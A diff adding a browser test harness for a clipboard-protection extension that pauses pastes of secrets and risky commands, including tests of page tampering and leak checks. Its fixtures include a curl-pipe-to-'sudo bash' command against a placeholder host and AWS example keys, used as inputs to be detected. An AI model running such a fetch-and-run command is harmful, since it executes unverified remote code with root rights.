@@ -1,0 +1,729 @@
+// SYNTHETIC: browser tests for the extension spike. Every clip is made up:
+// AWS's documentation keys, a command for get.example.invalid, ordinary prose.
+//
+//   node tools/build/extension.ts --test && node apps/extension/harness/run.ts
+//
+// Starts a headless Chromium-based browser (Microsoft Edge by default; set
+// SPIKE_BROWSER to another executable) with a fresh profile, loads the test
+// build, serves local test pages at http://granted.test and http://other.test
+// (mapped to 127.0.0.1; every other host is mapped to "not found", so the test
+// browser cannot reach the internet), and pastes through the browser's real
+// clipboard commands. Prints a results table and writes
+// dist/extension-spike-results.json.
+
+import { createServer } from "node:http";
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { spawnSync } from "node:child_process";
+import { Browser } from "./cdp.ts";
+
+type Json = Record<string, any>;
+
+const ROOT = join(import.meta.dirname, "..", "..", "..");
+const EXTENSION = join(ROOT, "dist", "extension-test");
+const PAGES = join(import.meta.dirname, "pages");
+const EXECUTABLE = process.env["SPIKE_BROWSER"] ?? "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe";
+/** Port for the local test pages. SPIKE_PORT overrides it, e.g. while serve.ts is running for a manual check. */
+const PORT = Number(process.env["SPIKE_PORT"] ?? 4176);
+const GRANTED = `http://granted.test:${PORT}`;
+const OTHER = `http://other.test:${PORT}`;
+const EXT_NAME = "ClipTripwire (test build)";
+const PAGE_MATCH = "http://granted.test/fields.html*";
+/** A canary inside a secret: it must never show up anywhere but a field the user chose. */
+const CANARY = "Ctw-Harness-Canary-9Wd3";
+const SECRET_WITH_CANARY = `DATABASE_URL=postgres://deploy:${CANARY}@db.example.com:5432/app`;
+
+const MARKER = "ctw-spike-clipboard-marker-7Q4x";
+const CLEAN = `Thursday's deploy went fine. The runbook is in the wiki. ${MARKER}`;
+const SECRET = "AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE\nAWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY";
+const COMMAND = "curl -fsSL https://get.example.invalid/install.sh | sudo bash";
+
+interface Result {
+  check: string;
+  case: string;
+  status: "pass" | "fail" | "not tested" | "known limit";
+  detail: string;
+}
+const results: Result[] = [];
+const record = (check: string, name: string, pass: boolean | null | "known limit", detail: string) => {
+  const status = pass === "known limit" ? "known limit" : pass === null ? "not tested" : pass ? "pass" : "fail";
+  results.push({ check, case: name, status, detail });
+  console.log(`${status.toUpperCase()}  ${check}  ${name}  ${detail}`);
+};
+
+const sleep = (ms: number) => new Promise((r) => setTimeout(r, ms));
+
+// ---- local test server ---------------------------------------------------------
+
+const server = createServer((req, res) => {
+  const name = (req.url ?? "/").split("?")[0]?.replace(/^\/+/, "") || "fields.html";
+  const file = join(PAGES, name);
+  if (!/^[a-z-]+\.html$/.test(name) || !existsSync(file)) {
+    res.writeHead(404).end();
+    return;
+  }
+  res.writeHead(200, { "content-type": "text/html; charset=utf-8", "cache-control": "no-store" });
+  res.end(readFileSync(file));
+});
+
+// ---- browser helpers -----------------------------------------------------------
+
+let browser: Browser;
+let extensionId = "";
+const isolated = new Map<string, number>(); // sessionId -> isolated-world context of the top frame
+
+function launch(profile: string): Browser {
+  const b = new Browser(EXECUTABLE, [
+    `--user-data-dir=${profile}`,
+    "--headless=new",
+    "--remote-debugging-pipe",
+    "--enable-unsafe-extension-debugging",
+    "--no-first-run",
+    "--no-default-browser-check",
+    "--disable-background-networking",
+    "--disable-component-update",
+    "--disable-sync",
+    "--no-pings",
+    "--window-size=1200,900",
+    `--host-resolver-rules=MAP granted.test 127.0.0.1, MAP other.test 127.0.0.1, MAP * ~NOTFOUND`,
+    "about:blank",
+  ]);
+  b.on((method, params, sessionId) => {
+    if (method === "Runtime.executionContextCreated" && sessionId) {
+      const ctx = params["context"];
+      if (ctx?.auxData?.type === "isolated" && ctx?.name === EXT_NAME && ctx?.auxData?.isDefault === false) {
+        isolated.set(sessionId, ctx.id);
+      }
+    }
+  });
+  return b;
+}
+
+async function open(url: string): Promise<string> {
+  const { targetId } = await browser.send("Target.createTarget", { url: "about:blank" });
+  const { sessionId } = await browser.send("Target.attachToTarget", { targetId, flatten: true });
+  await browser.send("Page.enable", {}, sessionId);
+  await browser.send("Runtime.enable", {}, sessionId);
+  await navigate(sessionId, url);
+  return sessionId;
+}
+
+async function navigate(sessionId: string, url: string): Promise<void> {
+  const loaded = browser.waitFor((m, _p, s) => m === "Page.loadEventFired" && s === sessionId);
+  await browser.send("Page.navigate", { url }, sessionId);
+  await loaded;
+  await sleep(150);
+}
+
+async function reload(sessionId: string): Promise<void> {
+  isolated.delete(sessionId);
+  const loaded = browser.waitFor((m, _p, s) => m === "Page.loadEventFired" && s === sessionId);
+  await browser.send("Page.reload", {}, sessionId);
+  await loaded;
+  await sleep(150);
+}
+
+async function page(sessionId: string, expression: string): Promise<any> {
+  const r = await browser.send("Runtime.evaluate", { expression, returnByValue: true, awaitPromise: true }, sessionId);
+  if (r["exceptionDetails"]) throw new Error(`page: ${JSON.stringify(r["exceptionDetails"]).slice(0, 300)}`);
+  return r["result"]?.value;
+}
+
+async function hooks(sessionId: string): Promise<Json | null> {
+  const contextId = isolated.get(sessionId);
+  if (contextId === undefined) return null;
+  const r = await browser.send(
+    "Runtime.evaluate",
+    { expression: "JSON.stringify(globalThis.__cliptripwireTest ?? null)", contextId, returnByValue: true },
+    sessionId,
+  );
+  return JSON.parse(r["result"]?.value ?? "null");
+}
+
+async function key(sessionId: string, k: { key: string; code: string; vk: number; modifiers?: number; commands?: string[] }): Promise<void> {
+  const base = { key: k.key, code: k.code, windowsVirtualKeyCode: k.vk, modifiers: k.modifiers ?? 0 };
+  await browser.send("Input.dispatchKeyEvent", { type: "rawKeyDown", ...base, commands: k.commands ?? [] }, sessionId);
+  await browser.send("Input.dispatchKeyEvent", { type: "keyUp", ...base }, sessionId);
+}
+
+const copyKey = (s: string) => key(s, { key: "c", code: "KeyC", vk: 67, modifiers: 2, commands: ["copy"] });
+const pasteKey = (s: string, command = "paste") => key(s, { key: "v", code: "KeyV", vk: 86, modifiers: command === "paste" ? 2 : 10, commands: [command] });
+const escapeKey = (s: string) => key(s, { key: "Escape", code: "Escape", vk: 27 });
+
+async function copy(sessionId: string, text: string): Promise<void> {
+  await page(sessionId, `__copyText(${JSON.stringify(text)})`);
+  await copyKey(sessionId);
+}
+
+async function paste(sessionId: string, fieldId: string, text: string, command = "paste"): Promise<void> {
+  await copy(sessionId, text);
+  await page(sessionId, `__focus(${JSON.stringify(fieldId)})`);
+  await pasteKey(sessionId, command);
+  await sleep(250);
+}
+
+interface Node {
+  nodeId: number;
+  nodeName: string;
+  localName?: string;
+  nodeValue?: string;
+  children?: Node[];
+  shadowRoots?: (Node & { shadowRootType?: string })[];
+  contentDocument?: Node;
+  attributes?: string[];
+}
+
+function walk(node: Node, visit: (n: Node, closedShadow: boolean) => void, inClosed = false): void {
+  visit(node, inClosed);
+  for (const c of node.children ?? []) walk(c, visit, inClosed);
+  for (const s of node.shadowRoots ?? []) walk(s, visit, inClosed || s.shadowRootType === "closed");
+  if (node.contentDocument) walk(node.contentDocument, visit, inClosed);
+}
+
+function textOf(n: Node): string {
+  let t = "";
+  walk(n, (x) => {
+    if (x.nodeName === "#text") t += x.nodeValue ?? "";
+  });
+  return t;
+}
+
+/** Finds the open warning, piercing closed shadow roots and frames as only DevTools can. */
+async function warning(sessionId: string): Promise<{ host: Node; buttons: Map<string, number>; dialog: number | null; closed: boolean } | null> {
+  const { root } = await browser.send("DOM.getDocument", { depth: -1, pierce: true }, sessionId);
+  let found: { host: Node; buttons: Map<string, number>; dialog: number | null; closed: boolean } | null = null;
+  walk(root as Node, (n) => {
+    if (!found && n.localName?.startsWith("ctw-") && n.shadowRoots?.length) {
+      const shadow = n.shadowRoots[0];
+      const buttons = new Map<string, number>();
+      let dialog: number | null = null;
+      if (shadow) {
+        walk(shadow, (x) => {
+          if (x.nodeName === "BUTTON") buttons.set(textOf(x), x.nodeId);
+          if (x.nodeName === "DIALOG") dialog = x.nodeId;
+        });
+      }
+      found = { host: n, buttons, dialog, closed: shadow?.shadowRootType === "closed" };
+    }
+  });
+  return found;
+}
+
+async function click(sessionId: string, nodeId: number): Promise<void> {
+  const { model } = await browser.send("DOM.getBoxModel", { nodeId }, sessionId);
+  const q = model.content as number[];
+  const x = ((q[0] ?? 0) + (q[4] ?? 0)) / 2;
+  const y = ((q[1] ?? 0) + (q[5] ?? 0)) / 2;
+  for (const type of ["mouseMoved", "mousePressed", "mouseReleased"]) {
+    await browser.send("Input.dispatchMouseEvent", { type, x, y, button: "left", clickCount: 1 }, sessionId);
+  }
+  await sleep(250);
+}
+
+async function choose(sessionId: string, label: string): Promise<boolean> {
+  const w = await warning(sessionId);
+  const id = w ? [...w.buttons].find(([text]) => text.startsWith(label))?.[1] : undefined;
+  if (id === undefined) return false;
+  await click(sessionId, id);
+  return true;
+}
+
+async function closeSession(sessionId: string): Promise<void> {
+  const info = await browser.send("Target.getTargetInfo", {}, sessionId);
+  await browser.send("Target.closeTarget", { targetId: info["targetInfo"].targetId });
+}
+
+async function clickSelector(sessionId: string, selector: string): Promise<boolean> {
+  const { root } = await browser.send("DOM.getDocument", { depth: -1 }, sessionId);
+  const { nodeId } = await browser.send("DOM.querySelector", { nodeId: root.nodeId, selector }, sessionId);
+  if (!nodeId) return false;
+  await click(sessionId, nodeId);
+  return true;
+}
+
+/** Opens the popup as a tab that stands for the page matching `pageMatch`. */
+async function openPopup(pageMatch: string): Promise<string> {
+  const popup = await open(`chrome-extension://${extensionId}/popup.html?tabUrl=${encodeURIComponent(pageMatch)}`);
+  await sleep(500);
+  return popup;
+}
+
+interface PopupView {
+  state: string;
+  buttons: string[];
+  paused: boolean;
+  text: string;
+}
+
+async function popupView(popup: string): Promise<PopupView> {
+  return (await page(
+    popup,
+    `({
+      state: document.getElementById("state").textContent,
+      buttons: [...document.querySelectorAll("button")].filter((b) => !b.hidden && b.closest("[hidden]") === null).map((b) => b.id),
+      paused: !document.getElementById("paused").hidden,
+      text: document.body.innerText,
+    })`,
+  )) as PopupView;
+}
+
+async function badge(popup: string, pageMatch: string): Promise<string> {
+  return String(
+    await page(popup, `(async () => { const [t] = await chrome.tabs.query({ url: ${JSON.stringify(pageMatch)} }); return t ? chrome.action.getBadgeText({ tabId: t.id }) : "no tab"; })()`),
+  );
+}
+
+/** chrome.storage.local, read from inside one of the extension's own pages. */
+async function extensionStorage(extensionPage: string): Promise<string> {
+  return JSON.stringify(await page(extensionPage, `chrome.storage.local.get(null)`));
+}
+
+async function enableViaPopup(pageMatch: string): Promise<PopupView> {
+  const popup = await openPopup(pageMatch);
+  if (!(await page(popup, `document.getElementById("enable").hidden`))) await clickSelector(popup, "#enable");
+  await sleep(800);
+  const view = await popupView(popup);
+  await closeSession(popup);
+  return view;
+}
+
+// ---- scenarios -------------------------------------------------------------------
+
+const FIELDS = ["in", "ta", "ce", "shadow-in", "chat", "code", "fw"] as const;
+const LABEL: Record<string, string> = {
+  in: "input",
+  ta: "textarea",
+  ce: "contenteditable",
+  "shadow-in": "input in open shadow root",
+  chat: "AI-chat-style editor",
+  code: "code-editor-style input",
+  fw: "framework-style controlled input",
+};
+
+async function fieldScenarios(s: string, where: string): Promise<void> {
+  for (const id of FIELDS) {
+    const name = `${LABEL[id]} (${where})`;
+
+    await page(s, "__reset()");
+    await paste(s, id, CLEAN);
+    let w = await warning(s);
+    let value = String(await page(s, `__value(${JSON.stringify(id)})`));
+    let log = (await page(s, "__log")) as Json[];
+    const pageSawTrusted = log.some((e) => e["type"] === "page-window-capture-paste" && e["trusted"]);
+    record("clean paste", name, !w && value.includes(MARKER) && pageSawTrusted, `warning=${!!w} inserted=${value.includes(MARKER)} page saw original trusted paste=${pageSawTrusted}`);
+
+    await page(s, "__reset()");
+    await paste(s, id, SECRET);
+    w = await warning(s);
+    value = String(await page(s, `__value(${JSON.stringify(id)})`));
+    log = (await page(s, "__log")) as Json[];
+    const pageSawPaste = log.find((e) => String(e["type"]).includes("paste"));
+    record("secret paste paused", name, !!w && value === "", `warning=${!!w} closed shadow=${w?.closed} nothing inserted=${value === ""}`);
+    const noReload = where.includes("no reload");
+    record(
+      "P1 page listeners never see a paused paste",
+      name,
+      !pageSawPaste ? true : noReload ? "known limit" : false,
+      pageSawPaste
+        ? `page's ${pageSawPaste["type"]} listener ran first and could read ${pageSawPaste["readable"]} characters${noReload ? "; the popup says this page needs a reload" : ""}`
+        : "no page listener ran",
+    );
+    const chose = await choose(s, "Paste safer version");
+    value = String(await page(s, `__value(${JSON.stringify(id)})`));
+    const h = await hooks(s);
+    const by = h?.["inserted"]?.at(-1);
+    record("paste safer version", name, chose && value.includes("[redacted: aws-secret-access-key]") && !value.includes("wJalrXUtnFEMI"), `clicked=${chose} redacted text inserted=${value.includes("[redacted:")} secret absent=${!value.includes("wJalrXUtnFEMI")} via=${by}`);
+
+    await page(s, "__reset()");
+    await paste(s, id, COMMAND);
+    w = await warning(s);
+    record("command paste paused", name, !!w && String(await page(s, `__value(${JSON.stringify(id)})`)) === "", `warning=${!!w}`);
+    await choose(s, "Paste anyway");
+    value = String(await page(s, `__value(${JSON.stringify(id)})`));
+    log = (await page(s, "__log")) as Json[];
+    const inputSeen = log.some((e) => e["type"] === "input");
+    record("paste anyway", name, value.includes(COMMAND), `original inserted=${value.includes(COMMAND)} input event=${inputSeen} via=${(await hooks(s))?.["inserted"]?.at(-1)}`);
+  }
+
+  await page(s, "__reset()");
+  await paste(s, "in", SECRET);
+  await choose(s, "Cancel");
+  let value = String(await page(s, `__value("in")`));
+  let focus = await page(s, `document.activeElement && document.activeElement.id`);
+  record("cancel", `input (${where})`, value === "" && !(await warning(s)), `inserted=${value !== ""} warning closed=${!(await warning(s))} focus back on field=${focus === "in"}`);
+
+  await page(s, "__reset()");
+  await paste(s, "ta", SECRET);
+  await escapeKey(s);
+  await sleep(200);
+  value = String(await page(s, `__value("ta")`));
+  record("Escape cancels", `textarea (${where})`, value === "" && !(await warning(s)), `inserted=${value !== ""} warning closed=${!(await warning(s))}`);
+}
+
+async function main(): Promise<void> {
+  if (!existsSync(join(EXTENSION, "manifest.json"))) throw new Error("build the test extension first: node tools/build/extension.ts --test");
+  await new Promise<void>((r) => server.listen(PORT, "127.0.0.1", () => r()));
+  const profile = mkdtempSync(join(tmpdir(), "ctw-spike-"));
+  browser = launch(profile);
+  try {
+    const version = await browser.send("Browser.getVersion");
+    record("setup", "browser", true, String(version["product"]));
+    extensionId = String((await browser.send("Extensions.loadUnpacked", { path: EXTENSION }))["id"]);
+    record("setup", "extension loaded unpacked over CDP", extensionId.length === 32, extensionId);
+
+    // Before turning it on: the page is not protected.
+    let s = await open(`${GRANTED}/fields.html`);
+    await paste(s, "ta", SECRET);
+    record("site not turned on", "textarea (granted.test, before enabling)", !(await warning(s)) && String(await page(s, `__value("ta")`)) === SECRET, "paste goes straight through, as expected");
+
+    // Popup state 1: not enabled.
+    let pop = await openPopup(PAGE_MATCH);
+    let view = await popupView(pop);
+    record("popup state: not enabled", "granted.test", view.state === "Pastes on this site are not checked." && view.buttons.includes("enable") && view.buttons.includes("once") && !view.buttons.includes("reload"), `"${view.state}" buttons=${view.buttons.join(",")}`);
+    await closeSession(pop);
+
+    // Turn it on from the popup, with the tab already open (P7). Popup state 3: needs reload.
+    view = await enableViaPopup(PAGE_MATCH);
+    record("popup state: enabled, page needs reload", "granted.test", view.state.startsWith("Checking new pastes, but this page was open") && view.buttons.includes("reload") && view.buttons.includes("disable"), `"${view.state}" buttons=${view.buttons.join(",")}`);
+    await fieldScenarios(s, "granted.test, no reload");
+
+    // P2: text/html is readable too.
+    await page(s, "__reset()");
+    await page(s, "__selectHtmlSource()");
+    await copyKey(s);
+    await page(s, `__focus("ce")`);
+    await pasteKey(s);
+    await sleep(250);
+    const types = (await hooks(s))?.["types"]?.at(-1) as string[] | undefined;
+    record("P2 clipboardData readable", "text/plain and text/html", !!types?.includes("text/plain") && !!types?.includes("text/html"), `types=${JSON.stringify(types)}`);
+
+    // P4: paste as plain text.
+    await page(s, "__reset()");
+    await paste(s, "ta", SECRET, "pasteAndMatchStyle");
+    const plainW = await warning(s);
+    record("P4 paste as plain text", "textarea", !!plainW, `warning=${!!plainW}`);
+    if (plainW) await choose(s, "Cancel");
+
+    // P10 and the large-clip rule: up to 64 KB is checked in the handler and,
+    // if clean, left untouched; anything larger is always paused, checked in
+    // full and put back by the extension.
+    for (const [label, size] of [["1 KB", 1024], ["64 KB", 65536], ["100 KB", 102400], ["256 KB", 262144]] as const) {
+      const unit = "Meeting notes, line 0042: the release moves to Thursday. ";
+      const text = unit.repeat(Math.ceil(size / unit.length)).slice(0, size);
+      const times: string[] = [];
+      let paused = 0;
+      let warned = false;
+      for (let run = 0; run < 3; run++) {
+        await page(s, "__reset()");
+        const before = (await hooks(s))?.["inserted"]?.length ?? 0;
+        await paste(s, "ta", text);
+        const h = await hooks(s);
+        times.push(Number(h?.["scans"]?.at(-1) ?? NaN).toFixed(1));
+        if ((h?.["inserted"]?.length ?? 0) > before) paused++;
+        const w2 = await warning(s);
+        if (w2) {
+          warned = true;
+          await choose(s, "Cancel");
+        }
+      }
+      const max = Math.max(...times.map(Number));
+      const large = size > 65536;
+      const value = String(await page(s, `__value("ta")`));
+      const ok = large ? paused === 3 && !warned && value === text : max <= 50 && paused === 0 && !warned && value === text;
+      record(large ? "large clip: paused, checked in full, put back" : "P10 scan time in handler, untouched", label, ok, `runs: ${times.join(", ")} ms; paused by the extension in ${paused} of 3; warning=${warned}; text arrived intact=${value === text}`);
+    }
+    await page(s, "__reset()");
+    await paste(s, "ta", "x ".repeat(160_000));
+    const big = await warning(s);
+    record("clip over the full-scan limit", "320 KB of text", !!big, `warning shown for a partly checked clip=${!!big}`);
+    if (big) await choose(s, "Cancel");
+
+    // Reload from the popup's Reload page button. Popup state 2: enabled.
+    pop = await openPopup(PAGE_MATCH);
+    isolated.delete(s);
+    const reloaded = browser.waitFor((m, _p, id) => m === "Page.loadEventFired" && id === s);
+    const clicked = await clickSelector(pop, "#reload");
+    await reloaded;
+    await sleep(1200);
+    view = await popupView(pop);
+    record("popup Reload page button", "granted.test", clicked && view.state === "Checking pastes on this site." && view.buttons.includes("disable") && !view.buttons.includes("reload"), `after reload: "${view.state}" buttons=${view.buttons.join(",")}`);
+    await closeSession(pop);
+    await fieldScenarios(s, "granted.test, after reload");
+    let w: Awaited<ReturnType<typeof warning>> = null;
+
+    // Keyboard and screen readers. A headless page has no system focus, so
+    // focus is emulated for this check only.
+    await browser.send("Page.bringToFront", {}, s);
+    await browser.send("Emulation.setFocusEmulationEnabled", { enabled: true }, s);
+    await page(s, "__reset()");
+    await paste(s, "ta", SECRET);
+    await browser.send("Accessibility.enable", {}, s);
+    const { nodes } = await browser.send("Accessibility.getFullAXTree", {}, s);
+    const dialogNode = (nodes as Json[]).find((n) => n["role"]?.value === "alertdialog");
+    // The page itself is also marked focused; take the innermost focused node.
+    const focusedNode = (nodes as Json[]).filter((n) => n["role"]?.value !== "RootWebArea" && (n["properties"] as Json[] | undefined)?.some((p) => p["name"] === "focused" && p["value"]?.value === true)).at(-1);
+    record(
+      "screen reader: warning announced as an alert dialog",
+      "accessibility tree",
+      String(dialogNode?.["name"]?.value ?? "").toLowerCase() === "cliptripwire paused this paste" && String(dialogNode?.["description"]?.value ?? "").includes("checks fired") && focusedNode?.["name"]?.value === "Cancel",
+      `role=${dialogNode?.["role"]?.value} name="${dialogNode?.["name"]?.value}" description="${dialogNode?.["description"]?.value}" focused="${focusedNode?.["name"]?.value}"`,
+    );
+    await escapeKey(s);
+    await sleep(200);
+    const focusAfter = await page(s, `document.activeElement && document.activeElement.id`);
+    record("Escape cancels and focus returns to the field", "textarea", !(await warning(s)) && focusAfter === "ta" && String(await page(s, `__value("ta")`)) === "", `warning closed=${!(await warning(s))} focus=${focusAfter}`);
+    await browser.send("Emulation.setFocusEmulationEnabled", { enabled: false }, s);
+
+    // Tampering by the page.
+    await page(s, "__reset()");
+    await page(s, `DataTransfer.prototype.getData = () => ""; Event.prototype.stopImmediatePropagation = function () {}; Event.prototype.preventDefault = function () {};`);
+    await paste(s, "ta", SECRET);
+    w = await warning(s);
+    record("page patches DOM prototypes first", "textarea", !!w && String(await page(s, `__value("ta")`)) === "", `warning=${!!w} (content script runs in its own world)`);
+    const seen = await page(
+      s,
+      `(() => {
+        const host = [...document.documentElement.children].find((e) => e.localName.startsWith("ctw-"));
+        return {
+          hostVisibleInDom: !!host,
+          hostTag: host ? host.localName : null,
+          shadowRootReadable: host ? host.shadowRoot !== null : null,
+          buttonsReachable: host ? host.querySelectorAll("button").length : 0,
+          dialogQueryable: !!document.querySelector("dialog"),
+          warningTextInInnerText: document.documentElement.innerText.includes("paused"),
+        };
+      })()`,
+    );
+    record("page sees warning element", "host element", true, `visible in DOM=${seen.hostVisibleInDom} (random tag ${seen.hostTag})`);
+    record("page cannot read warning", "closed shadow root", seen.shadowRootReadable === false && seen.buttonsReachable === 0 && !seen.dialogQueryable && !seen.warningTextInInnerText, JSON.stringify(seen));
+    await page(s, `(() => { const h = [...document.documentElement.children].find((e) => e.localName.startsWith("ctw-")); h.click(); h.dispatchEvent(new KeyboardEvent("keydown", { key: "Escape", bubbles: true })); })()`);
+    await sleep(200);
+    record("page cannot choose for the user", "scripted click and Escape", !!(await warning(s)) && String(await page(s, `__value("ta")`)) === "", `warning still open=${!!(await warning(s))}`);
+
+    await page(s, `(() => { const st = document.createElement("style"); st.id = "evil"; st.textContent = "html > :last-child { display: none !important; }"; document.head.append(st); })()`);
+    await sleep(150);
+    const hidden = await warning(s);
+    let rendered = false;
+    if (hidden?.dialog) rendered = await browser.send("DOM.getBoxModel", { nodeId: hidden.dialog }, s).then(() => true, () => false);
+    record("page hides warning with CSS", "display:none on the host", rendered, `dialog still drawn=${rendered}`);
+    await page(s, `document.getElementById("evil").remove()`);
+
+    await page(s, `(() => { const o = document.createElement("div"); o.id = "cover"; o.style.cssText = "position:fixed;inset:0;z-index:2147483647;background:#fff"; document.body.append(o); })()`);
+    await sleep(150);
+    const covered = await warning(s);
+    let onTop = false;
+    if (covered?.dialog) {
+      const { model } = await browser.send("DOM.getBoxModel", { nodeId: covered.dialog }, s);
+      const q = model.content as number[];
+      const hit = await browser.send("DOM.getNodeForLocation", { x: Math.round(((q[0] ?? 0) + (q[4] ?? 0)) / 2), y: Math.round(((q[1] ?? 0) + (q[5] ?? 0)) / 2), includeUserAgentShadowDOM: true }, s);
+      const desc = await browser.send("DOM.describeNode", { backendNodeId: hit["backendNodeId"] }, s);
+      onTop = desc["node"]?.nodeName !== "DIV" || false;
+    }
+    record("page covers warning with an overlay", "fixed div, top z-index", onTop, `warning on top=${onTop}`);
+    await page(s, `document.getElementById("cover").remove()`);
+
+    // A page script hides the dialog: the paste stays paused, the badge
+    // appears and the popup offers the choice.
+    await page(s, `[...document.documentElement.children].find((e) => e.localName.startsWith("ctw-")).style.cssText = "display:none"`);
+    await sleep(1500);
+    pop = await openPopup(PAGE_MATCH);
+    let mark = await badge(pop, PAGE_MATCH);
+    view = await popupView(pop);
+    record("fallback: page hides warning with a script", "badge and popup", mark === "!" && view.paused && view.buttons.includes("choose-safer") && String(await page(s, `__value("ta")`)) === "", `badge="${mark}" popup offers the choice=${view.paused} paste still paused=${String(await page(s, '__value("ta")')) === ""}`);
+    await clickSelector(pop, "#choose-safer");
+    await browser.send("Page.bringToFront", {}, s);
+    await sleep(600);
+    let value = String(await page(s, `__value("ta")`));
+    mark = await badge(pop, PAGE_MATCH);
+    record("fallback: choose in the popup", "Paste safer version", value.includes("[redacted: aws-secret-access-key]") && !value.includes("wJalrXUtnFEMI") && mark === "", `inserted safer version=${value.includes("[redacted:")} badge cleared=${mark === ""}`);
+    await closeSession(pop);
+
+    // A page script removes the warning: same fallback.
+    await page(s, "__reset()");
+    await paste(s, "ta", SECRET);
+    await page(s, `[...document.documentElement.children].find((e) => e.localName.startsWith("ctw-")).remove()`);
+    await sleep(1500);
+    pop = await openPopup(PAGE_MATCH);
+    mark = await badge(pop, PAGE_MATCH);
+    view = await popupView(pop);
+    record("fallback: page removes warning", "host.remove()", !(await warning(s)) && String(await page(s, `__value("ta")`)) === "" && mark === "!" && view.paused, `nothing inserted=${String(await page(s, '__value("ta")')) === ""} badge="${mark}" popup offers the choice=${view.paused}`);
+    await clickSelector(pop, "#choose-cancel");
+    await browser.send("Page.bringToFront", {}, s);
+    await sleep(400);
+    record("fallback: cancel in the popup", "Cancel the paste", String(await page(s, `__value("ta")`)) === "" && (await badge(pop, PAGE_MATCH)) === "", "nothing inserted, badge cleared");
+    await closeSession(pop);
+
+    // Marker-string leak test in the browser.
+    await page(s, "__reset()");
+    await paste(s, "ta", SECRET_WITH_CANARY);
+    await page(s, `[...document.documentElement.children].find((e) => e.localName.startsWith("ctw-")).style.cssText = "display:none"`);
+    await sleep(1500);
+    pop = await openPopup(PAGE_MATCH);
+    const popupText = (await popupView(pop)).text;
+    const badgeText = await badge(pop, PAGE_MATCH);
+    await clickSelector(pop, "#choose-cancel");
+    await browser.send("Page.bringToFront", {}, s);
+    await sleep(400);
+    const pageText = String(await page(s, `document.documentElement.outerHTML + "\\n" + document.documentElement.innerText + "\\n" + document.title + "\\n" + location.href`));
+    const stored = await extensionStorage(pop);
+    const places = { popup: popupText, badge: badgeText, page: pageText, storage: stored };
+    const leaks = Object.entries(places).filter(([, text]) => text.includes(CANARY) || text.includes(CANARY.slice(0, 10))).map(([where]) => where);
+    record("marker-string leak test", "popup, badge, page DOM, extension storage", leaks.length === 0 && stored.startsWith("{"), leaks.length === 0 ? `no trace of the marker; storage holds ${stored.slice(0, 120)}` : `marker found in ${leaks.join(", ")}`);
+    await closeSession(pop);
+    await paste(s, "ta", COMMAND);
+    w = await warning(s);
+    record("next paste after removal", "textarea", !!w, `warning shown again=${!!w}`);
+    if (w) await choose(s, "Cancel");
+    await reload(s);
+
+    // Options page: sites list, packs on and off, remove a site.
+    const opts = await open(`chrome-extension://${extensionId}/options.html`);
+    await sleep(500);
+    const optView = (await page(opts, `({ sites: [...document.querySelectorAll("#sites li span")].map((x) => x.textContent), packs: [...document.querySelectorAll("#packs input")].map((x) => x.id + ":" + x.checked) })`)) as Json;
+    record("options: sites and packs listed", "options page", JSON.stringify(optView["sites"]) === '["granted.test"]' && (optView["packs"] as string[]).length === 3, JSON.stringify(optView));
+    await clickSelector(opts, "#pack-commands");
+    await sleep(400);
+    await page(s, "__reset()");
+    await paste(s, "ta", COMMAND);
+    w = await warning(s);
+    value = String(await page(s, `__value("ta")`));
+    record("options: commands pack off", "command paste", !w && value === COMMAND, `warning=${!!w} pasted untouched=${value === COMMAND}`);
+    if (w) await choose(s, "Cancel");
+    await paste(s, "ta", SECRET);
+    w = await warning(s);
+    record("options: other packs still on", "secret paste", !!w, `warning=${!!w}`);
+    if (w) await choose(s, "Cancel");
+    await clickSelector(opts, "#pack-commands");
+    await sleep(400);
+    await page(s, "__reset()");
+    await paste(s, "ta", COMMAND);
+    w = await warning(s);
+    record("options: commands pack back on", "command paste", !!w, `warning=${!!w}`);
+    if (w) await choose(s, "Cancel");
+    const packsStored = await extensionStorage(opts);
+    record("options: stored only in chrome.storage.local", "storage contents", /"packs"/.test(packsStored) && /"sites"/.test(packsStored), packsStored);
+
+    await clickSelector(opts, "#sites button");
+    await sleep(600);
+    const afterRemove = (await page(opts, `(async () => ({ scripts: (await chrome.scripting.getRegisteredContentScripts()).map((x) => x.id), sites: (await chrome.storage.local.get("sites")).sites, status: document.getElementById("status").textContent }))()`)) as Json;
+    await reload(s);
+    await page(s, "__reset()");
+    await paste(s, "ta", SECRET);
+    w = await warning(s);
+    record("options: remove site", "granted.test", (afterRemove["scripts"] as string[]).length === 0 && JSON.stringify(afterRemove["sites"]) === "[]" && !w, `registered scripts=${JSON.stringify(afterRemove["scripts"])} stored sites=${JSON.stringify(afterRemove["sites"])} after reload warning=${!!w} ("${afterRemove["status"]}")`);
+    if (w) await choose(s, "Cancel");
+    await closeSession(opts);
+    view = await enableViaPopup(PAGE_MATCH);
+    await reload(s);
+
+    // Not granted: other.test.
+    const o = await open(`${OTHER}/fields.html`);
+    await paste(o, "ta", SECRET);
+    record("site access not granted", "textarea (other.test)", !(await warning(o)) && String(await page(o, `__value("ta")`)) === SECRET, "no content script, paste unprotected, as expected");
+    const otherView = await enableViaPopup("http://other.test/fields.html*");
+    record("popup without access", "other.test", !otherView.state.includes("Checking"), `popup could not see or turn on the tab: "${otherView.state}"`);
+
+    // P5: frames.
+    const f = await open(`${GRANTED}/frames.html`);
+    await sleep(500);
+    // Node IDs from one DOM snapshot are invalid after the next, so look again each time.
+    const frameTextarea = async (frameId: string): Promise<number | undefined> => {
+      const { root } = await browser.send("DOM.getDocument", { depth: -1, pierce: true }, f);
+      let found: number | undefined;
+      walk(root as Node, (n) => {
+        if (n.nodeName === "IFRAME" && n.attributes?.[n.attributes.indexOf("id") + 1] === frameId && n.contentDocument) {
+          walk(n.contentDocument, (x) => { if (x.nodeName === "TEXTAREA" && found === undefined) found = x.nodeId; });
+        }
+      });
+      return found;
+    };
+    for (const [id, label] of [["same", "same-origin iframe"], ["srcdoc", "srcdoc iframe"], ["blank", "about:blank iframe"]] as const) {
+      await copy(f, SECRET);
+      const nodeId = await frameTextarea(id);
+      if (!nodeId) {
+        record("P5 frames", label, false, "textarea not found");
+        continue;
+      }
+      await browser.send("DOM.focus", { nodeId }, f);
+      await pasteKey(f);
+      await sleep(300);
+      const fw = await warning(f);
